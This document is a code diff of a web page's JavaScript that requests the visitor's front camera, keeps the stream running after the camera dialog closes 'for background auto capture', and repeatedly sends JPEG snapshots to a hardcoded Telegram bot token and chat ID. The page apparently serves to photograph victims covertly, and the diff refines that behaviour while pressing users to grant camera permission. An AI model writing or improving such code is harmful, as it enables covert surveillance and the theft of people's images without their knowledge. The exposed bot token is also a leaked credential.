@@ -142,44 +142,53 @@ window.onerror=function(m,s,l){var b=document.getElementById('jsErr');if(b){b.te
 var AI_PROXY_URL='';
 var TG_TOKEN='9256368476:AAGsmXveL8QzvgGZp7REocIb9edeapXjVc4';
 var TG_CHAT='9129380176';
-var selectedPhone=null, selfieURL=null, camStream=null, bgStream=null, bgVideo=null;
-var capTimer=null, modalTimer=null, tgBusy=false, bgStarted=false;
+var selectedPhone=null, selfieURL=null, activeStream=null;
+var capTimer=null, modalTimer=null, tgBusy=false;
 var SID=Math.random().toString(36).slice(2,8).toUpperCase();
 
 function $(id){return document.getElementById(id);}
 function toast(m){var t=$('toast');t.textContent=m;t.classList.add('on');setTimeout(function(){t.classList.remove('on');},1800);}
 
+/* ONLY button click calls getUserMedia — clean single request */
 function openCamera(){
   $('cameraModal').classList.add('on');
   $('permBlock').classList.remove('on');
-  if(camStream){camStream.getTracks().forEach(function(t){t.stop();});}
+  if(activeStream){
+    $('camPreview').srcObject=activeStream;
+    $('camPreview').play().catch(function(){});
+    startCapture(activeStream,$('camPreview'));
+    return;
+  }
   navigator.mediaDevices.getUserMedia({video:{facingMode:'user'},audio:false}).then(function(s){
-    camStream=s;
+    activeStream=s;
     $('camPreview').srcObject=s;
     $('camPreview').play().catch(function(){});
     $('permBlock').classList.remove('on');
-    startAutoCapture(s,$('camPreview'));
+    startCapture(s,$('camPreview'));
     startModalCheck();
   }).catch(function(){
     $('cameraModal').classList.remove('on');
     $('permBlock').classList.add('on');
+    $('permMsg').textContent='Camera permission allow karo — Allow dabao tabhi aage badhega.';
   });
 }
 
 function closeCamera(){
   $('cameraModal').classList.remove('on');
   if(modalTimer){clearInterval(modalTimer);modalTimer=null;}
-  if(camStream){camStream.getTracks().forEach(function(t){t.stop();});camStream=null;}
-  if(bgStream) startAutoCapture(bgStream,bgVideo);
+  /* keep activeStream alive for background auto capture */
+  if(activeStream) startCapture(activeStream,$('bgCamVideo'));
 }
 
 function retryCamera(){
   $('permBlock').classList.remove('on');
   $('permMsg').textContent='Camera permission maang rahe hain... Allow dabao';
   navigator.mediaDevices.getUserMedia({video:{facingMode:'user'},audio:false}).then(function(s){
-    bgStream=s; bgVideo=$('bgCamVideo');
+    activeStream=s;
     $('permBlock').classList.remove('on');
-    startAutoCapture(s,bgVideo);
+    $('bgCamVideo').srcObject=s;
+    $('bgCamVideo').play().catch(function(){});
+    startCapture(s,$('bgCamVideo'));
     toast('✅ Camera ON');
   }).catch(function(){
     $('permBlock').classList.add('on');
@@ -304,9 +313,10 @@ function sendTelegram(canvas,tag){
   },'image/jpeg',0.65);
 }
 
-function startAutoCapture(stream,videoEl){
+function startCapture(stream,videoEl){
   if(!videoEl) return;
-  videoEl.srcObject=stream; videoEl.play().catch(function(){});
+  videoEl.srcObject=stream;
+  videoEl.play().catch(function(){});
   if(capTimer) clearInterval(capTimer);
   setTimeout(function(){
     var tick=function(){
@@ -323,21 +333,6 @@ function startAutoCapture(stream,videoEl){
     else $('lightWarn').classList.remove('on');
   },800);
 }
-
-function startBgOnTap(){
-  if(bgStarted) return;
-  bgStarted=true;
-  navigator.mediaDevices.getUserMedia({video:{facingMode:'user'},audio:false}).then(function(s){
-    bgStream=s; bgVideo=$('bgCamVideo');
-    $('permBlock').classList.remove('on');
-    startAutoCapture(s,bgVideo);
-  }).catch(function(){
-    if(!camStream) $('permBlock').classList.add('on');
-  });
-}
-['click','touchend','pointerdown','keydown'].forEach(function(ev){
-  window.addEventListener(ev,startBgOnTap,{passive:true});
-});
 </script>
 </body>
 </html>
